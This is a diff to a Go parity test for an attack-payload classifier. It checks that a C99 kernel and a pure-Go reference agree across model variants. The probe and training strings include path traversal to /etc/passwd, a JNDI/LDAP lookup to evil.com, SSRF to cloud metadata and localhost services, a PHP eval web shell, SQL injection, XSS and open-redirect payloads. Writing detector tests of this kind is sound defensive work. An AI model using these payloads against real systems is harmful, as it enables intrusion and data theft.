@@ -6,7 +6,8 @@ import (
 )
 
 // TestCFastPureGoParity verifies that the single-CGO-call C99 -O3 fused inference kernel
-// produces numerically identical predictions (< 1e-3 confidence delta, 100% label match)
+// (including DeepV3 + Branchless Oblivious GBDT + Neyman-Pearson Class Biases + Matryoshka Downgrade)
+// produces numerically identical predictions (< 1e-4 confidence delta, 100% label match)
 // to the pure-Go reference implementation across diverse payloads and both v2 & v3 models.
 func TestCFastPureGoParity(t *testing.T) {
 	pm, err := DefaultPayloadModel()
@@ -25,27 +26,133 @@ func TestCFastPureGoParity(t *testing.T) {
 		"../../../../etc/passwd",
 		"${jndi:ldap://evil.com/a}",
 		"http://169.254.169.254/latest/meta-data/",
+		"redirect=https://evil.example.com/login?next=/dashboard",
 		"Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)",
 		"sqlmap/1.8.4#stable (https://sqlmap.org)",
 		"User-agent: *\nDisallow: /admin/\nSitemap: https://example.com/sitemap.xml",
 		"[Unit]\nDescription=Edge Service\n[Service]\nExecStart=/usr/bin/edge\n",
 		"<?php eval($_POST['cmd']); ?>",
+		"!function(e,t){\"use strict\";function n(r){return r&&r.nodeType===1?r.innerHTML:\"\"}}(window,document);",
 	}
 
-	for _, s := range probes {
-		v2 := EmbedPayload2xString(s)
-		pC := pm.predictSliceCoreMode(v2[:], false, true)
-		pGo := pm.predictSliceCoreMode(v2[:], false, false)
+	verifyParity := func(tag string, m *Model, dim int) {
+		t.Helper()
+		for _, s := range probes {
+			var vec []float32
+			if dim == DimPVec {
+				v1 := EmbedPayloadString(s)
+				vec = v1[:]
+			} else {
+				v2 := EmbedPayload2xString(s)
+				vec = v2[:]
+			}
+			pC := m.predictSliceCoreMode(vec, false, true)
+			pGo := m.predictSliceCoreMode(vec, false, false)
 
-		if pC.Label != pGo.Label || pC.IsAttack != pGo.IsAttack || pC.IsOOD != pGo.IsOOD {
-			t.Errorf("C99 vs pure-Go verdict mismatch on %q: C=%s(atk=%v,ood=%v,conf=%.5f) vs Go=%s(atk=%v,ood=%v,conf=%.5f)",
-				s, pC.Label, pC.IsAttack, pC.IsOOD, pC.Confidence, pGo.Label, pGo.IsAttack, pGo.IsOOD, pGo.Confidence)
+			if pC.Label != pGo.Label || pC.IsAttack != pGo.IsAttack || pC.IsOOD != pGo.IsOOD {
+				t.Errorf("[%s] C99 vs pure-Go verdict mismatch on %q: C=%s(atk=%v,ood=%v,conf=%.6f) vs Go=%s(atk=%v,ood=%v,conf=%.6f)",
+					tag, s, pC.Label, pC.IsAttack, pC.IsOOD, pC.Confidence, pGo.Label, pGo.IsAttack, pGo.IsOOD, pGo.Confidence)
+			}
+			if diff := math.Abs(float64(pC.Confidence - pGo.Confidence)); diff >= 1e-4 {
+				t.Errorf("[%s] C99 vs pure-Go confidence drift %.7f (>= 1e-4) on %q: C=%.6f Go=%.6f",
+					tag, diff, s, pC.Confidence, pGo.Confidence)
+			}
+			if diff := math.Abs(float64(pC.AttackProb - pGo.AttackProb)); diff >= 1e-4 {
+				t.Errorf("[%s] C99 vs pure-Go attackProb drift %.7f (>= 1e-4) on %q: C=%.6f Go=%.6f",
+					tag, diff, s, pC.AttackProb, pGo.AttackProb)
+			}
+			if diff := math.Abs(float64(pC.ProtoSimilarity - pGo.ProtoSimilarity)); diff >= 1e-4 {
+				t.Errorf("[%s] C99 vs pure-Go protoSim drift %.7f (>= 1e-4) on %q: C=%.6f Go=%.6f",
+					tag, diff, s, pC.ProtoSimilarity, pGo.ProtoSimilarity)
+			}
 		}
-		if diff := math.Abs(float64(pC.Confidence - pGo.Confidence)); diff > 2e-3 {
-			t.Errorf("C99 vs pure-Go confidence drift %.6f on %q: C=%.5f Go=%.5f", diff, s, pC.Confidence, pGo.Confidence)
+	}
+
+	verifyParity("DefaultPayloadModel-128d", pm, DimPVec2x)
+	pm64, err := pm.Downgrade(DimPVec)
+	if err != nil {
+		t.Fatalf("Downgrade(64): %v", err)
+	}
+	verifyParity("DefaultPayloadModel-Downgrade64d", pm64, DimPVec)
+
+	// Train a compact Hybrid DeepV3 + ObliviousForestV3 + Neyman-Pearson Bias model,
+	// verify MarshalBinary/DecodeModel round-trip, Downgrade(64) tree pruning, Upgrade(256), and < 1e-4 parity.
+	var trainSet []Sample
+	seedClasses := []struct {
+		cls      string
+		hardNeg  bool
+		examples []string
+	}{
+		{ClassSQLi, false, []string{"1' OR '1'='1'-- ", "admin' UNION SELECT 1,2,3-- ", "1; SELECT pg_sleep(5)--", "' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))--"}},
+		{ClassXSS, false, []string{"<script>alert(1)</script>", "<svg/onload=confirm(1)>", "javascript:alert(document.domain)", "<img src=x onerror=alert(1)>"}},
+		{ClassOpenRedirect, false, []string{"redirect=https://evil.com/phish", "next=//attacker.org/login", "returnUrl=https://bad.io/cb", "url=https://evil.example/a"}},
+		{ClassSSRF, false, []string{"url=http://169.254.169.254/latest/meta-data/", "dest=http://127.0.0.1:8080/admin", "target=gopher://127.0.0.1:6379/_INFO", "u=http://localhost:9200/_cat"}},
+		{ClassBenignCodeJS, true, []string{
+			"function renderSelect(e){return e.querySelector('select.option')||null;}",
+			"!function(t,n){\"use strict\";var r=document.createElement(\"div\");t.exports=r}(module,exports);",
+			"export const fetchConfig = async (url) => { const res = await fetch(url); return res.json(); };",
+			"package main\nimport \"fmt\"\nfunc main() { fmt.Println(\"SELECT mode enabled\") }\n",
+		}},
+		{ClassBenignNaturalText, false, []string{
+			"Quarterly security review summary for regional warehouse operations and logistics.",
+			"Please submit your reimbursement receipts before Friday afternoon.",
+			"The architecture workshop covers distributed consensus and database indexing.",
+			"Customer feedback highlights faster checkout latency after the CDN upgrade.",
+		}},
+	}
+	for rep := 0; rep < 6; rep++ {
+		for _, sc := range seedClasses {
+			for _, ex := range sc.examples {
+				trainSet = append(trainSet, NewPayloadSample2x(sc.cls, ex, sc.hardNeg))
+			}
 		}
-		if diff := math.Abs(float64(pC.ProtoSimilarity - pGo.ProtoSimilarity)); diff > 1e-4 {
-			t.Errorf("C99 vs pure-Go protoSim drift %.6f on %q: C=%.5f Go=%.5f", diff, s, pC.ProtoSimilarity, pGo.ProtoSimilarity)
-		}
+	}
+
+	cfg := DefaultTrainConfig(SpacePayload)
+	cfg.InputDim = DimPVec2x
+	cfg.Epochs = 12
+	cfg.BatchSize = 32
+	cfg.TreeCount = 16
+	cfg.TreeDepth = 4
+	hybrid, err := Train(trainSet, cfg)
+	if err != nil {
+		t.Fatalf("Train hybrid V3+GBDT: %v", err)
+	}
+	if hybrid.ObliviousTreeCount() <= 0 {
+		t.Fatalf("expected ObliviousTreeCount() > 0 on trained hybrid model, got %d", hybrid.ObliviousTreeCount())
+	}
+	hybridCal, err := hybrid.CalibrateNeymanPearsonBiases(trainSet[:48])
+	if err != nil {
+		t.Fatalf("CalibrateNeymanPearsonBiases: %v", err)
+	}
+	rawBytes, err := hybridCal.MarshalBinary()
+	if err != nil {
+		t.Fatalf("MarshalBinary hybridCal: %v", err)
+	}
+	reloaded, err := DecodeModel(rawBytes)
+	if err != nil {
+		t.Fatalf("DecodeModel hybridCal: %v", err)
+	}
+	if reloaded.ObliviousTreeCount() != hybridCal.ObliviousTreeCount() {
+		t.Fatalf("reloaded tree count %d != %d", reloaded.ObliviousTreeCount(), hybridCal.ObliviousTreeCount())
+	}
+	verifyParity("HybridV3+GBDT+NP-128d", reloaded, DimPVec2x)
+
+	down64, err := reloaded.Downgrade(DimPVec)
+	if err != nil {
+		t.Fatalf("reloaded.Downgrade(64): %v", err)
+	}
+	if down64.ObliviousTreeCount() <= 0 || down64.ObliviousTreeCount() > reloaded.ObliviousTreeCount() {
+		t.Fatalf("expected Matryoshka prefix trees retained in Downgrade(64), got %d (from %d)",
+			down64.ObliviousTreeCount(), reloaded.ObliviousTreeCount())
+	}
+	verifyParity("HybridV3+GBDT+NP-Downgrade64d", down64, DimPVec)
+
+	up256, err := reloaded.Upgrade(DimPVec4x)
+	if err != nil {
+		t.Fatalf("reloaded.Upgrade(256): %v", err)
+	}
+	if up256.ObliviousTreeCount() != reloaded.ObliviousTreeCount() {
+		t.Fatalf("Upgrade(256) lost oblivious trees: got %d want %d", up256.ObliviousTreeCount(), reloaded.ObliviousTreeCount())
 	}
 }
